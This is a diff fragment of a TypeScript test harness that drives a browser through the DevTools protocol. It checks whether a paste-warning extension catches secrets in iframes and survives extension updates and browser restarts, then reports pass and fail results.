+      const again = (await frameTextarea(id)) ?? nodeId;
+      const obj = await browser.send("DOM.resolveNode", { nodeId: again }, f);
+      const val = await browser.send("Runtime.callFunctionOn", { objectId: obj["object"].objectId, functionDeclaration: "function () { return this.value; }", returnByValue: true }, f);
+      const inserted = val["result"]?.value === SECRET;
+      record("P5 frames", label, !!fw && !inserted, `warning=${!!fw} inserted=${inserted}`);
+      if (fw) await choose(f, "Cancel");
+    }
+
+    // Cross-origin frame (other.test, not granted): a separate process, reached through auto-attach.
+    const attached = browser.waitFor((m, p) => m === "Target.attachedToTarget" && p["targetInfo"]?.type === "iframe");
+    await browser.send("Target.setAutoAttach", { autoAttach: true, waitForDebuggerOnStart: false, flatten: true }, f);
+    const child = String((await attached)["sessionId"]);
+    await browser.send("Runtime.enable", {}, child);
+    await sleep(300);
+    await copy(f, SECRET);
+    await page(f, `document.getElementById("cross").focus()`);
+    await page(child, `document.getElementById("ta").focus()`);
+    await pasteKey(f);
+    await sleep(300);
+    const crossValue = String(await page(child, `document.getElementById("ta").value`));
+    const crossScript = isolated.has(child);
+    record("P5 frames", "cross-origin iframe, not granted", crossValue === SECRET && !crossScript, `content script present=${crossScript} inserted=${crossValue === SECRET} (unprotected, as expected)`);
+
+    // P9: an update (loading the same unpacked folder again) in the same session.
+    s = await open(`${GRANTED}/fields.html`);
+    const again = String((await browser.send("Extensions.loadUnpacked", { path: EXTENSION }))["id"]);
+    await sleep(500);
+    await reload(s);
+    await paste(s, "ta", SECRET);
+    w = await warning(s);
+    record("P9 extension update (same unpacked folder loaded again)", "same ID", again === extensionId && !!w, `same ID=${again === extensionId} registration survived=${!!w}`);
+    if (w) await choose(s, "Cancel");
+
+    // P9: browser restart with the same profile.
+    await browser.close();
+    isolated.clear();
+    browser = launch(profile);
+    await sleep(1500);
+    // Is the extension loaded at all after the restart? Ask its own page.
+    const probe = await open(`chrome-extension://${extensionId}/popup.html`).then(
+      async (p) => {
+        const state = await page(p, `(async () => ({
+          scripts: (await chrome.scripting.getRegisteredContentScripts()).map((x) => x.id),
+          origins: (await chrome.permissions.getAll()).origins,
+          stored: (await chrome.storage.local.get("sites")).sites ?? null,
+        }))()`).catch((e: Error) => ({ error: e.message.slice(0, 120) }));
+        return state as Json;
+      },
+      (e: Error) => ({ error: e.message.slice(0, 120) }) as Json,
+    );
+    const back = !probe["error"];
+    s = await open(`${GRANTED}/fields.html`);
+    await paste(s, "ta", SECRET);
+    w = await warning(s);
+    record("P9 browser restart", "same profile", back ? !!w : null, back ? `extension present after restart; registration survived=${!!w}; state=${JSON.stringify(probe)}` : "not testable here: an extension loaded through the DevTools protocol is not kept across a restart, so this needs a manual run with the extension loaded from edge://extensions");
+    if (w) await choose(s, "Cancel");
+  } finally {
+    await browser.close();
+    server.close();
+    rmSync(profile, { recursive: true, force: true });
+  }
+
+  // Did the test touch the computer's own clipboard? Answered as yes or no only.
+  const check = spawnSync("powershell", ["-NoProfile", "-Command", `(Get-Clipboard -Raw) -like '*${MARKER}*'`], { encoding: "utf8" });
+  const answer = check.stdout.trim();
+  record("setup", "test kept off the system clipboard", answer === "True" || answer === "False" ? answer === "False" : null, answer === "True" || answer === "False" ? `system clipboard holds test text=${answer}` : "could not check: Windows refused clipboard access to the test process");
+
+  mkdirSync(join(ROOT, "dist"), { recursive: true });
+  writeFileSync(join(ROOT, "dist", "extension-spike-results.json"), JSON.stringify(results, null, 2));
+  const count = (status: Result["status"]) => results.filter((r) => r.status === status).length;
+  console.log(`\n${count("pass")} passed, ${count("fail")} failed, ${count("known limit")} known limits, ${count("not tested")} not tested`);
+}
+
+main().catch((error: unknown) => {
+  console.error(error instanceof Error ? error.stack : String(error));
+  process.exitCode = 1;
+  server.close();
+});
